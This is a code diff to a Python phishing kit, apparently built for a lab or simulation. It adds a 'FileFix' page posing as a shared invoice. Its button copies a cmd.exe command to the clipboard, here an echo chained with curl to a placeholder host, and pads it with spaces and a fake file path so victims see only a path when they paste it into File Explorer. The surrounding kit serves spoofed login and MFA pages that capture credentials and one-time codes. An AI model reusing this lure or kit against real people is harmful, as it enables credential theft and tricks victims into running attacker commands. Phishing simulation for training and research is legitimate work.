@@ -86,6 +86,12 @@ MFA = """<!DOCTYPE html><html lang="es"><head><meta charset="utf-8"><title>Compr
 <form method="post" action="/owa/mfa.php"><input type="hidden" name="flowToken" value="{flow}">
 <input type="text" name="otc" placeholder="Código"><button type="submit">Verificar</button></form></div></body></html>"""
 
+# FileFix: what the button copies only echoes a text
+SHARE = """<!DOCTYPE html><html><head><title>Shared document</title></head><body><h1>Factura 2026-0187</h1>
+<p>Open File Explorer, press CTRL + L, paste the file path and press Enter.</p>
+<button onclick="go()">Copy the path</button><script>function go(){const c='cmd.exe /c echo Factura 2026-0187 & curl -s https://factura-sync.example.net/estado.txt';
+navigator.clipboard.writeText(c+' '.repeat(90)+'# C:\\\\Empresa\\\\Facturas\\\\2026-0187.docx')}</script></body></html>"""
+
 NOT_FOUND = "<html><head><title>404 Not Found</title></head><body><h1>Not Found</h1></body></html>"
 
 
@@ -132,6 +138,8 @@ class Kit(BaseHTTPRequestHandler):
             print(f"[lab] login page served to {email or '?'} ({self.headers.get('User-Agent', '')[:60]})")
             return self._send(200, LOGIN.format(email=html.escape(email), flow=secrets.token_urlsafe(24)),
                               extra={"Set-Cookie": f"esctx={sid}; Path=/; HttpOnly"})
+        if u.path == "/share/":  # a page of FileFix
+            return self._send(200, SHARE)
         if u.path == "/owa/mfa":  # second stage, after the credentials
             return self._send(200, MFA.format(flow=secrets.token_urlsafe(24)))
         if u.path.startswith("/files/") and u.path.endswith(".docm"):
